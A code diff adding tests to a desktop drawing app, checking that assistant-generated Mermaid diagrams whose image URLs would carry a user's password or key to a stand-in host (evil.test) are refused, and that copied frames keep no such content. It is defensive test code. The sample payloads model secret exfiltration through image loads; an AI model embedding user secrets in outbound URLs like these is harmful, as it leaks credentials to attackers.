@@ -15,6 +15,8 @@ import { createTabActions } from "../../../../apps/desktop/src/lib/tab-actions.t
 import { FileWatcher } from "../../../../apps/desktop/src/lib/watcher.ts";
 import { createDrawingFiles, drawingFiles, quitAfterSavingDrawings, withOpenDrawings } from "../../../../apps/desktop/src/components/drawing-files.ts";
 import { ExcalidrawFrame, type ExcalidrawFrameApi, type Scene } from "../../../../apps/desktop/src/components/excalidraw-frame.tsx";
+import { createSecretVault } from "@markdraw/ai/secret-vault.ts";
+import { setSecretFinder } from "../lib/held-address.ts";
 import { writeGeneratedDrawing } from "../../../../apps/desktop/src/components/generate-drawing.ts";
 
 vi.mock("../lib/dnd/index.ts", async (importOriginal) => ({
@@ -1235,6 +1237,55 @@ describe("a drawing that would load from an address (MRK-286)", () => {
     expect(saved().elements.at(-1)).toEqual({ id: "mermaid" });
     expect(saved().elements[1]!.customData).toEqual(FRAME.customData);
     expect(Object.keys(saved().files).sort()).toEqual(["bare", "flat", "odd", "page", "spaced", "web"]);
+  });
+
+  it("a diagram of the assistant with a password or a key is not given to the canvas", async () => {
+    const value = "madeUpHunter2Value77x";
+    const vault = createSecretVault();
+    vault.scrub(`${["pass", "word"].join("")}: ${value}`);
+    setSecretFinder(vault.around);
+    try {
+      const t = await app();
+      await t.open(two);
+      const drawn: string[] = [];
+      const answer = { ok: true, mode: "append", added: 1, removed: 0 };
+      Object.assign(t.pane.guest()!, { applyMermaid: async (input: { mermaid: string }) => { drawn.push(input.mermaid); return answer; } });
+      const draw = (mermaid: string) => t.apis.get("/a/two.excalidraw")!.applyMermaid({ mermaid, mode: "append" });
+      for (const secret of [KEY, value, `${["pass", "word"].join("")}: ${value}`]) {
+        for (const image of [`"//evil.test/${secret}"`, `"https://evil.test/${secret}"`, `//evil.test/${secret}`]) {
+          const result = await draw(`flowchart LR\nA@{ img: ${image} }`);
+          expect(result).toEqual({
+            ok: false, mode: "append", added: 0, removed: 0,
+            error: "Nothing was drawn: this diagram has a password or key of the user in it, and drawing it can send it out. Write the diagram without it.",
+          });
+        }
+      }
+      expect(drawn).toEqual([]);
+      expect(await draw('flowchart LR\nA@{ img: "//a.test/x.png" }')).toEqual(answer);
+      expect(drawn).toEqual(['flowchart LR\nA@{ img: "//a.test/x.png" }']);
+    } finally {
+      setSecretFinder(createSecretVault().around);
+    }
+  });
+
+  it("a frame and a picture that are copied to another drawing keep their content there", async () => {
+    const t = await app();
+    await t.open(one);
+    const copied = report(t.pane.guest()).elements!.slice(1) as Shape[];
+    expect(copied.map(({ type }) => type)).toEqual(["iframe", "iframe", "image"]);
+    // This one names a picture that it never had: it gets none from the other drawing.
+    disk.set("/a/two.excalidraw", JSON.stringify({ elements: [{ id: "two", type: "image", fileId: "bare" }], files: {} }));
+    await t.open(two);
+    await t.pane.guest()!.save(report(t.pane.guest(), (shapes) => [...shapes, ...copied]));
+    await written();
+    const other = JSON.parse(disk.get("/a/two.excalidraw")!) as ReturnType<typeof saved>;
+    expect(other.elements.map(({ customData }) => customData)).toEqual([undefined, FRAME.customData, UNNAMED.customData, undefined]);
+    expect(other.files).toEqual({ web: FILES.web });
+    expect(disk.get(PATH)).toBe(JSON.stringify(DRAWING));
+    // Opened again, it is kept from the canvas like any other.
+    await t.open(one);
+    await t.open(two);
+    expect(JSON.stringify(given(t.pane.guest()))).not.toMatch(/evil\.test|ghp_/);
   });
 
   it("a drawing with no file is checked in the same way", async () => {
